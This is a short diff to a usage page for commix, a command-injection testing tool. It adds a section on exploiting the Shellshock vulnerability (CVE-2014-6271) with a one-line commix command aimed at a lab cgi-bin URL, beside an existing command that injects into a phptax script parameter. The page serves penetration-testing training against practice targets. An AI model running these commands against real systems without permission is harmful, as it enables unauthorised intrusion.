@@ -27,6 +27,10 @@
 
 `root@kali:~/commix# python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=INJECT_HERE&pdf=make" --user-agent="Mozilla/4.0 Mozilla4_browser" --technique="file-based" --root-dir="/"`
 
+#### 8. Exploiting [CVE-2014-6271/Shellshock] (https://pentesterlab.com/exercises/cve-2014-6271):
+
+`root@kali:~/commix# python commix.py --url="http://192.168.178.4/cgi-bin/status/" --shellshock`
+
 ***
 # Other examples
 
